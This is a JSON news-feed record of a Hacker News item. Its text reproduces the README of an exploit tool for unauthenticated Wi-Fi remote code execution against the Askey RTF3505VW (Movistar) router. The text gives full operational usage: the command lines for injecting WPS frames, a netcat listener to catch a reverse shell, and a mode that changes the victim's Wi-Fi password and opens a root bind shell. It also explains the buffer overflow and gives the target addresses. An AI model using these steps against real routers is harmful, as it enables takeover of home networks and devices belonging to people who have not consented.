@@ -1,0 +1,32 @@
+{
+ "id": "48cd21824a010d8c",
+ "kind": "news",
+ "url": "https://github.com/Ionavel/WPSplinter-askey",
+ "title": "Broadcom WPS RCE Exploit to the Askey RTF3505VW (Movistar)",
+ "source_id": "hn-front",
+ "source": "Hacker News front page",
+ "tier": 3,
+ "published_at": "2026-12-25T03:09:24+00:00",
+ "fetched_at": "2026-12-25T06:49:17+00:00",
+ "summary": "Article URL: https://github.com/Ionavel/WPSplinter-askey Comments URL: https://news.ycombinator.com/item?id=51045685 Points: 15 # Comments: 0",
+ "text": "Port of WPSplinter (Broadcom wps_monitor RCE) to the Askey RTF3505VW (Movistar GPON HGU).\nUnauthenticated WPS frame injection over Wi-Fi → root code execution → Wi-Fi takeover + bind shell. One shot, no prior network access needed.\nFull write-up (with screenshots): https://ionavel.github.io/posts/wps-rce-on-movistar-router/\nFrom a monitor-mode Wi-Fi adapter, with no connection to the target network:\n- Injects a fake WPS handshake (raw 802.11 frame injection)\n- Exploits a fragment-reassembly buffer overflow in wps_monitor (EAP-WSC, declared_len=0xFFFF)\n- Executes MIPS32 big-endian shellcode as root on the router\n- Changes the Wi-Fi SSID and password (--pwn mode)\n- Opens a bind shell on a specified port (--bindport)\n- Linux with a monitor-mode capable Wi-Fi adapter (e.g., Alfa AWUS036ACH)\n- Python 3 with scapy installed\n- Root privileges (raw socket injection)\npip install --user scapysudo ~/venvs/scapy/bin/python3 \\\n  WPSplinter.py -i <interface> -b <router-bssid> \\\n  -t askey_rtf3505vw --mode check# Terminal 1: start listener\nnc -lvnp 4444\n# Terminal 2: fire exploit\nsudo ~/venvs/scapy/bin/python3 \\\n  WPSplinter.py -i <interface> -b <router-bssid> \\\n  -t askey_rtf3505vw --mode rce --lhost <your-ip> --lport 4444\nChanges the router's Wi-Fi SSID/password and opens a root bind shell in a single shot:\nsudo ~/venvs/scapy/bin/python3 \\\n  WPSplinter.py -i <interface> -b <router-bssid> \\\n  -t askey_rtf3505vw --mode rce --pwn --bindport 31337\nThen join the pwned Wi-Fi network (password 12345678) and connect:\nnc 192.168.1.1 31337\nFrom the shell, or simply reboot the router:\nexport LD_LIBRARY_PATH=/lib:/lib/private:/usr/lib\nnvram set wl0_ssid=<original-ssid>\nnvram set wl0_wpa_psk=<original-psk>\nnvram commit\n- One shot per boot: the exploit kills wps_monitor. Reboot the router before retrying.\n- RF-kill: rfkill unblock <phy> if the adapter is soft-blocked after boot.\n- WPS lockdown: reboot the router if you see \"WPS session locked\".\n- No prompt: the shell has no prompt (raw dup2 socket, no controlling TTY). Commands execute blind — type id, press Enter, see the output.\n- scapy path: sudo doesn't see --user pip installs. Use a dedicated venv: python3 -m venv ~/venvs/scapy && ~/venvs/scapy/bin/pip install scapy, then run with sudo ~/venvs/scapy/bin/python3.\nBroadcom's wps_monitor daemon reassembles fragmented EAP-WSC messages into a fixed .bss buffer. The declared-length field (declared_len) is checked with a sltu comparison against the buffer size, but a value of 0xFFFF bypasses this guard entirely. A multi-fragment WSC message then overflows the reassembly buffer and overwrites function pointers (STA+0x1048, STA+0x104c) with the shellcode address. Because .bss is mapped RWX (no NX), the shellcode executes in place.\nVulnerability discovered and reported by Quentin Kaiser. PoC exploit by Ricardo José RF.\nThe port required changing one value: the STA struct base address (sta_addr), from 0x438C60 (MitraStar) to 0x4378B0 (Askey RTF3505VW). Every struct-relative offset is identical between the two firmware builds.\nNew functionality added in this port:\n- --pwn mode: fire-and-forget Wi-Fi SSID/PSK change via nvram set + nvram commit\n- --pwn --bindport combined mode: fork() shellcode — child changes Wi-Fi config and exits, parent opens a bind shell\n- --mode check: safe vulnerability confirmation (no code execution)\n- ASKEY_RTF3505VW target profile: ready-to-use profile with all derived addresses\n- Ricardo José RF — original WPSplinter PoC exploit and the base codebase this port builds on\n- Quentin Kaiser — vulnerability discovery and research on Broadcom wps_monitor internals\nThis tool is provided for educational and authorized security testing purposes only.\nMIT — see file for details.",
+ "text_kind": "full",
+ "content_hash": "ebde0876ea1cf426",
+ "classification": [
+  {
+   "domain": "cybersecurity",
+   "micro_topic": "cybersecurity.exploits",
+   "score": 8,
+   "confidence": "HIGH"
+  },
+  {
+   "domain": "cybersecurity",
+   "micro_topic": "cybersecurity.vulnerabilities",
+   "score": 6,
+   "confidence": "HIGH"
+  }
+ ],
+ "collector": "rss",
+ "source_country": null,
+ "countries": []
+}
